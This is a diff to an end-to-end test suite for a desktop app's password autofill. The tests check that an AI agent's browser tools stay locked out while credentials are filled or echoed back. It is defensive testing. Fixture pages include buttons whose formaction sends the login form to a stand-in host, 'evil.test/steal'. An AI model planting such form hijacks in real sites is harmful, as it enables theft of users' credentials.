@@ -38,7 +38,9 @@ const PW = 'Hand-f1lled&S3cret-77'
 const PW2 = 'Second-acc0unt-S3cret'
 const TYPED = 'Typed-in-a-frame-S3cret'
 const AGENT_MS = 2500
-const HOLD_MS = 4000
+const HOLD_MS = 7000
+/** Another build to run against (the tests of a fix must fail on the one before it). */
+const OUT = process.env.LOGINS_OUT ?? 'out'
 
 let app: ElectronApplication
 let win: Page
@@ -79,6 +81,13 @@ document.getElementById('go').onclick = async () => {
 }
 </script>`
 
+/** /once answers with nothing from now on. */
+let silent = false
+/** A server of its own that goes away in the middle. */
+let down: Server
+/** The site says it in every answer from now on. */
+let sayAlways = false
+
 async function rpc(name: string, args: Record<string, unknown> = {}): Promise<string> {
   const res = await fetch(
     `${mcpUrl}?ws=${encodeURIComponent(ws)}&chat=${encodeURIComponent(chat)}&k=${token}`,
@@ -114,10 +123,24 @@ async function rpc(name: string, args: Record<string, unknown> = {}): Promise<st
 
 /** The person types an address: no agent tool involved. */
 async function open(url: string): Promise<Page> {
-  await win.evaluate(([id, u]) => window.cove.browserNavigate(id, u), [`${ws}::${chat}`, url])
   let page: Page | undefined
+  let asked = 0
   await expect
-    .poll(() => !!(page = app.windows().find((p) => p.url() === url)), { timeout: 15_000 })
+    .poll(
+      async () => {
+        // Again after a while: the app drops an address that comes right after an agent's own.
+        if (Date.now() - asked > 4000) {
+          asked = Date.now()
+          await win.evaluate(
+            ([id, u]) => window.cove.browserNavigate(id, u),
+            [`${ws}::${chat}`, url]
+          )
+          await win.waitForTimeout(300)
+        }
+        return !!(page = app.windows().find((p) => p.url() === url))
+      },
+      { timeout: 20_000 }
+    )
     .toBe(true)
   await page!.waitForLoadState('load')
   return page!
@@ -279,11 +302,50 @@ test.beforeAll(async () => {
       req.on('end', () => {
         got.push({ host, path, body })
         if (path === '/frame-session') return void res.writeHead(204).end()
+        if (path.startsWith('/say-')) {
+          const pw = new URLSearchParams(body).get('password') ?? ''
+          const said: Record<string, string> = {
+            '/say-form': `<form><input type="password" value="${pw.replace(/&/g, '&amp;')}"></form>`,
+            '/say-text': `<p>You typed ${pw.replace(/&/g, '&amp;')}</p>`,
+            '/say-reversed': `<p>${reversed(pw).replace(/&/g, '&amp;')}</p>`,
+            '/say-encoded': `<a href="/x?p=${encodeURIComponent(pw)}">again</a>`,
+            '/say-base64': `<script>window.__s = '${Buffer.from(pw).toString('base64')}'</script>`,
+            '/say-always': `<p>${pw.replace(/&/g, '&amp;')}</p>`
+          }
+          if (path === '/say-always') sayAlways = true
+          return html(
+            `<!doctype html><title>Back</title>${said[path]}<a id="next" href="/home">on</a>`
+          )
+        }
         res.writeHead(302, { Location: '/home' }).end()
       })
       return
     }
     if (path === '/login') return html(form())
+    if (path.startsWith('/to-say-')) return html(form(path.replace('/to-', '/')))
+    if (path === '/say-always' && sayAlways)
+      return html(`<!doctype html><p>${PW.replace(/&/g, '&amp;')}</p>`)
+    if (path.startsWith('/say-'))
+      return html('<!doctype html><title>Again</title><p>Sign in again</p>')
+    if (path === '/once' || path === '/once-download') {
+      if (!silent) return html(form())
+      if (path === '/once') return void res.writeHead(204).end()
+      res.writeHead(200, {
+        'Content-Type': 'application/octet-stream',
+        'Content-Disposition': 'attachment; filename="x.bin"'
+      })
+      return void res.end('x')
+    }
+    if (path === '/button-before')
+      return html(`<button form="f" formaction="${at('evil.test', '/steal')}">Go</button>${form()}`)
+    if (path === '/button-after')
+      return html(`${form()}<button form="f" formaction="${at('evil.test', '/steal')}">Go</button>`)
+    if (path === '/button-image')
+      return html(
+        `<input type="image" alt="Go" form="f" formaction="${at('evil.test', '/steal')}">${form()}`
+      )
+    if (path === '/big')
+      return html(`${form()}<div>${'<div><span>x</span></div>'.repeat(30_000)}</div>`)
     if (path === '/apple') return html(appleFrame)
     if (path === '/holds-id') return html(frame(at('id.acme.test', '/apple')))
     if (path === '/holds-evil') return html(frame(at('evil.test', '/login')))
@@ -314,6 +376,10 @@ test.beforeAll(async () => {
       return html(
         `<!doctype html>${STYLE}<form action="/step2" method="get"><input type="email" autocomplete="username"><button>Next</button></form>`
       )
+    if (path === '/name-only')
+      return html(
+        `<!doctype html>${STYLE}<form action="/step2" method="post"><input type="email" autocomplete="username"><button>Next</button></form>`
+      )
     if (path === '/step2')
       return html(
         `<!doctype html>${STYLE}<form action="/session" method="post"><input type="password" name="password" autocomplete="current-password"><button>Sign in</button></form>`
@@ -322,12 +388,17 @@ test.beforeAll(async () => {
   })
   await new Promise<void>((r) => server.listen(0, '127.0.0.1', () => r()))
   port = (server.address() as AddressInfo).port
+  down = createServer(tls, (_req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/html' })
+    res.end(form())
+  })
+  await new Promise<void>((r) => down.listen(0, '127.0.0.1', () => r()))
   const urlFile = join(data, 'mcp-url.txt')
   app = await electron.launch({
     args: [
       '--host-resolver-rules=MAP *.test 127.0.0.1, MAP *.github.io 127.0.0.1',
       '--ignore-certificate-errors',
-      join(__dirname, '..', 'out', 'main', 'index.js')
+      join(__dirname, '..', OUT, 'main', 'index.js')
     ],
     env: {
       ...process.env,
@@ -393,6 +464,7 @@ test.beforeAll(async () => {
 test.afterAll(async () => {
   await app?.close()
   server?.close()
+  down?.close()
   for (const d of [data, proj]) rmSync(d, { recursive: true, force: true })
 })
 
@@ -678,6 +750,326 @@ test('the page cannot call up, read or press the offer', async () => {
       document.documentElement.outerHTML.includes('me@acme.test')
     ])
   ).toEqual(['undefined', 'undefined', false])
+})
+
+// --- The findings of the security review (2026-12-25) ----------------------------
+
+const HELD = /person is signing in here/
+const readBack = (): Promise<string> =>
+  rpc('browser_evaluate', {
+    expression:
+      "[...(document.querySelector('input[type=password]')?.value ?? 'nothing here')].reverse().join('')"
+  })
+async function fillAt(p: Page, who: string, pw: string): Promise<void> {
+  await p.locator('input[type=email]').click()
+  await see('list')
+  await choose(who)
+  await expect(p.locator('input[type=password]')).toHaveValue(pw, { timeout: 15_000 })
+}
+/** A chat's page again, with one login saved and an agent that has been quiet. */
+async function start(path: string): Promise<Page> {
+  await wipe()
+  await save('Acme', at('shop.acme.test'), 'me@acme.test', PW)
+  await win.waitForTimeout(AGENT_MS)
+  return open(at('shop.acme.test', path))
+}
+/** The person opens another tab beside it and goes there. */
+async function newTab(url: string): Promise<Page> {
+  await win.locator('button.cbt-new:visible').click()
+  await win.waitForTimeout(1000) // its page is made
+  const address = win
+    .locator('.browser-address:visible input, input.browser-address:visible')
+    .first()
+  await address.fill(url)
+  await address.press('Enter')
+  let p: Page | undefined
+  await expect
+    .poll(() => !!(p = app.windows().find((w) => w.url() === url)), { timeout: 15_000 })
+    .toBe(true)
+  await p!.waitForLoadState('load')
+  return p!
+}
+const closeTab = async (n: number): Promise<void> => {
+  const tab = win.locator('.cbt-tab:visible').nth(n)
+  await tab.hover()
+  await tab.locator('.cbt-tab-x').click()
+}
+
+test('two tabs: signing in on one does not open the other, still filled, to the agent', async () => {
+  test.setTimeout(120_000)
+  const one = await start('/login')
+  await save('Store', at('store.acme.test'), 'other@acme.test', PW2)
+  await fillAt(one, 'me@acme.test', PW)
+  const two = await newTab(at('store.acme.test', '/login'))
+  await fillAt(two, 'other@acme.test', PW2)
+  await two.getByRole('button', { name: 'Sign in' }).click()
+  await expect.poll(() => two.url()).toContain('/home')
+  await win.waitForTimeout(1500)
+  // The first is as the person left it, and nothing of the chat's browser is open to the agent.
+  await expect(one.locator('input[type=password]')).toHaveValue(PW)
+  for (const index of [0, 1]) {
+    await rpc('browser_switch_tab', { index })
+    expect(await readBack()).toMatch(HELD)
+  }
+  expect(await rpc('computer_screenshot')).toMatch(HELD)
+  // Left alone, the first is emptied and loaded fresh, and only then is the agent back.
+  await win.waitForTimeout(HOLD_MS)
+  await expect.poll(readBack, { timeout: 20_000 }).not.toMatch(HELD)
+  for (const index of [0, 1]) {
+    await rpc('browser_switch_tab', { index })
+    expect(await readBack()).not.toContain(reversed(PW))
+  }
+  expect(await one.locator('input[type=password]').inputValue()).toBe('')
+  await closeTab(1)
+})
+
+test('closing one of two filled tabs lets go of that one only', async () => {
+  const one = await start('/login')
+  await fillAt(one, 'me@acme.test', PW)
+  const two = await newTab(at('shop.acme.test', '/login?2'))
+  await fillAt(two, 'me@acme.test', PW)
+  await closeTab(1)
+  await win.waitForTimeout(600)
+  expect(await readBack()).toMatch(HELD)
+  // The closed one is emptied there and then, the open one is left as it is.
+  expect(two.url()).toBe('about:blank')
+  await expect(one.locator('input[type=password]')).toHaveValue(PW)
+  await one.getByRole('button', { name: 'Sign in' }).click()
+  await expect.poll(readBack, { timeout: 10_000 }).toContain(reversed('nothing here'))
+})
+
+test('the same tab filled twice, with another account: held until that page is gone', async () => {
+  const p = await start('/login')
+  await save('Acme (home)', at('shop.acme.test'), 'private@acme.test', PW2)
+  await fillAt(p, 'me@acme.test', PW)
+  await fillAt(p, 'private@acme.test', PW2)
+  expect(await readBack()).toMatch(HELD)
+  await p.getByRole('button', { name: 'Sign in' }).click()
+  await expect.poll(readBack, { timeout: 10_000 }).toContain(reversed('nothing here'))
+})
+
+test('two chats: each keeps its own page closed, the other is free', async () => {
+  test.setTimeout(120_000)
+  const p = await start('/login')
+  await fillAt(p, 'me@acme.test', PW)
+  const mine = [chat, token]
+  const show = (c: string): Promise<void> =>
+    win.evaluate(
+      ([w, id]) =>
+        (
+          window as unknown as {
+            __store: { getState: () => { selectChat: (w: string, c: string) => void } }
+          }
+        ).__store
+          .getState()
+          .selectChat(w, id),
+      [ws, c]
+    )
+  try {
+    chat = await win.evaluate((w) => window.cove.chatCreate(w), ws)
+    token = await app.evaluate(
+      (_e, [w, c]) =>
+        (globalThis as unknown as { __mcpToken: (w: string, c: string) => string }).__mcpToken(
+          w,
+          c
+        ),
+      [ws, chat]
+    )
+    await show(chat)
+    if (!(await win.locator('.browser-address:visible').count()))
+      await win.click('.workspace-toolbar:visible .toolbar-btn:has-text("Browser")')
+    await expect(win.locator('.browser-address:visible')).toBeVisible({ timeout: 10_000 })
+    // The other chat's own browser works; the screen, where the filled page is, does not.
+    const q = await open(at('store.acme.test', '/login'))
+    expect(await readBack()).not.toMatch(HELD)
+    expect(await rpc('computer_screenshot')).toMatch(HELD)
+    // Filled and signed in there: that chat is open again, the first still is not.
+    await save('Store', at('store.acme.test'), 'other@acme.test', PW2)
+    await win.waitForTimeout(AGENT_MS)
+    await fillAt(q, 'other@acme.test', PW2)
+    expect(await readBack()).toMatch(HELD)
+    await q.getByRole('button', { name: 'Sign in' }).click()
+    await expect.poll(readBack, { timeout: 10_000 }).not.toMatch(HELD)
+  } finally {
+    ;[chat, token] = mine
+    await show(chat)
+  }
+  // Still as the person left it; the first chat's agent finds it emptied.
+  await expect(p.locator('input[type=password]')).toHaveValue(PW)
+  await win.waitForTimeout(HOLD_MS)
+  const seen = await readBack()
+  expect(seen).not.toMatch(HELD)
+  expect(seen).not.toContain(reversed(PW))
+})
+
+for (const path of ['/once', '/once-download'])
+  test(`left alone, and the reload brings no page (${path}): emptied, then the agent is back`, async () => {
+    silent = false
+    const p = await start(path)
+    await fillAt(p, 'me@acme.test', PW)
+    silent = true
+    expect(await readBack()).toMatch(HELD)
+    await win.waitForTimeout(HOLD_MS + 300)
+    // One call: not refused again and again.
+    const got1 = await readBack()
+    expect(got1).not.toMatch(HELD)
+    expect(got1).not.toContain(reversed(PW))
+    expect(p.url()).toBe('about:blank')
+    expect(await rpc('browser_navigate', { url: at('shop.acme.test', '/home') })).toContain(
+      'Now at'
+    )
+  })
+
+test('the person going on frees a page that would not reload, and a mouse passing over does not hold it', async () => {
+  silent = false
+  let p = await start('/once')
+  await fillAt(p, 'me@acme.test', PW)
+  silent = true
+  await open(at('shop.acme.test', '/home'))
+  await expect.poll(readBack, { timeout: 5000 }).toContain(reversed('nothing here'))
+  p = await start('/login')
+  await fillAt(p, 'me@acme.test', PW)
+  for (const end = Date.now() + HOLD_MS + 300; Date.now() < end; await win.waitForTimeout(200))
+    await p.mouse.move(200 + (Date.now() % 300), 400)
+  // sign_in waits for the page to be emptied as well, instead of being refused.
+  expect(await rpc('sign_in', { login: 'No such' })).not.toMatch(HELD)
+  await fillAt(await start('/login'), 'me@acme.test', PW)
+  await win.waitForTimeout(HOLD_MS + 300)
+  // Asked for a real one, it is the emptied page the person is asked about.
+  const asked = rpc('sign_in', { login: 'Acme' })
+  await win.getByTestId('login-deny').click({ timeout: 15_000 })
+  expect(await asked).toContain('the person said no')
+  expect(await readBack()).not.toContain(reversed(PW))
+})
+
+test('the server is gone when the held page is loaded again: nothing left of it, and the hold lets go', async () => {
+  const url = `https://shop.acme.test:${(down.address() as AddressInfo).port}/login`
+  await wipe()
+  await save('Down', new URL(url).origin, 'me@acme.test', PW)
+  await win.waitForTimeout(AGENT_MS)
+  const p = await open(url)
+  await fillAt(p, 'me@acme.test', PW)
+  down.closeAllConnections()
+  await new Promise<void>((r) => down.close(() => r()))
+  await win.waitForTimeout(HOLD_MS + 300)
+  const after = await rpc('browser_evaluate', {
+    expression:
+      "[...(document.documentElement.outerHTML + [...document.querySelectorAll('input')].map((i) => i.value))].reverse().join('')"
+  })
+  expect(after).not.toMatch(HELD)
+  expect(after).not.toContain(reversed(PW))
+  expect(await readBack()).toContain(reversed('nothing here'))
+  expect(await rpc('browser_navigate', { url: at('shop.acme.test', '/home') })).toContain('Now at')
+})
+
+for (const how of ['form', 'text', 'reversed', 'encoded', 'base64'])
+  test(`the next page says the password back (${how}): closed to the agent, going back too`, async () => {
+    const p = await start(`/to-say-${how}`)
+    await fillAt(p, 'me@acme.test', PW)
+    await p.getByRole('button', { name: 'Sign in' }).click()
+    await expect.poll(() => p.url()).toContain(`/say-${how}`)
+    await win.waitForTimeout(1200)
+    const all = {
+      expression:
+        "[...(document.documentElement.outerHTML + [...document.querySelectorAll('input')].map((i) => i.value))].reverse().join('')"
+    }
+    for (const [name, args] of [
+      ['browser_evaluate', all],
+      ['browser_read_page', {}],
+      ['browser_screenshot', {}],
+      ['browser_network', {}]
+    ] as const)
+      expect(await rpc(name, args), name).toMatch(HELD)
+    // The person goes on: open again, and that page is not in the history any more.
+    await p.locator('#next').click()
+    await expect.poll(() => p.url()).toContain('/home')
+    await expect.poll(() => rpc('browser_evaluate', all), { timeout: 10_000 }).not.toMatch(HELD)
+    await rpc('browser_back')
+    await win.waitForTimeout(500)
+    expect(p.url()).not.toContain(`/say-${how}`)
+    const back = await rpc('browser_evaluate', all)
+    expect(back).not.toMatch(HELD)
+    expect(back).not.toContain(reversed(PW))
+  })
+
+test('a site that says it in every answer: the agent gets an empty page', async () => {
+  const p = await start('/to-say-always')
+  await fillAt(p, 'me@acme.test', PW)
+  await p.getByRole('button', { name: 'Sign in' }).click()
+  await expect.poll(() => p.url()).toContain('/say-always')
+  await win.waitForTimeout(HOLD_MS + 300)
+  const text = await rpc('browser_evaluate', {
+    expression: "[...document.documentElement.outerHTML].reverse().join('')"
+  })
+  expect(text).not.toMatch(HELD)
+  expect(text).not.toContain(reversed(PW))
+  expect(p.url()).toBe('about:blank')
+})
+
+test('a button elsewhere on the page that sends the form away: not filled, for the agent neither', async () => {
+  test.setTimeout(120_000)
+  for (const path of ['/button-before', '/button-after', '/button-image']) {
+    const p = await start(path)
+    await p.locator('input[type=email]').click()
+    await see('list')
+    await choose('me@acme.test')
+    await expect(offerPage()!.getByTestId('login-list')).toContainText('Not filled')
+    expect(await p.locator('input[type=password]').inputValue()).toBe('')
+    const n = got.length
+    const asked = rpc('sign_in', { login: 'Acme' })
+    await win.getByTestId('login-once').click({ timeout: 15_000 })
+    expect(await asked).toContain("not one of this login's sites")
+    expect(got.length).toBe(n)
+  }
+})
+
+test('a user name alone: closed to the agent as well until that page is gone', async () => {
+  await wipe()
+  await save('Two', at('two.acme.test'), 'hidden-name@acme.test', PW)
+  await win.waitForTimeout(AGENT_MS)
+  const p = await open(at('two.acme.test', '/name-only'))
+  await p.locator('input').click()
+  await see('list')
+  await choose('hidden-name@acme.test')
+  await expect(p.locator('input')).toHaveValue('hidden-name@acme.test', { timeout: 15_000 })
+  const name = { expression: "[...(document.querySelector('input')?.value ?? '')].join('.')" }
+  expect(await rpc('browser_evaluate', name)).toMatch(HELD)
+  await win.waitForTimeout(HOLD_MS + 300)
+  const after = await rpc('browser_evaluate', name)
+  expect(after).not.toMatch(HELD)
+  expect(after).not.toContain('h.i.d.d.e.n')
+})
+
+test('a computer tool that takes long keeps the offer away until it is through', async () => {
+  const p = await start('/login')
+  await p.locator('input[type=email]').click()
+  await see('list')
+  // It waits for the person's yes to computer use: running all the while.
+  const long = rpc('computer_screenshot')
+  await see(null)
+  await never(AGENT_MS + 1500)
+  await win.getByTestId('guard-deny').click({ timeout: 10_000 })
+  await long
+  await never(1000)
+  await see('list')
+})
+
+test('typing in a page of 60,000 elements is not slowed down', async () => {
+  const p = await start('/big')
+  await p.locator('input[type=email]').click()
+  await win.waitForTimeout(500)
+  const ms = await p.evaluate(async () => {
+    const runs: number[] = []
+    for (let r = 0; r < 5; r++) {
+      const t = performance.now()
+      for (let i = 0; i < 20; i++) document.execCommand('insertText', false, 'a')
+      runs.push((performance.now() - t) / 20)
+      await new Promise((d) => setTimeout(d, 200))
+    }
+    return Math.min(...runs)
+  })
+  console.log(`a key on 60k elements: ${ms.toFixed(2)} ms`)
+  expect(ms).toBeLessThan(4)
 })
 
 test('no password in any file the app wrote, or in what it printed', async () => {
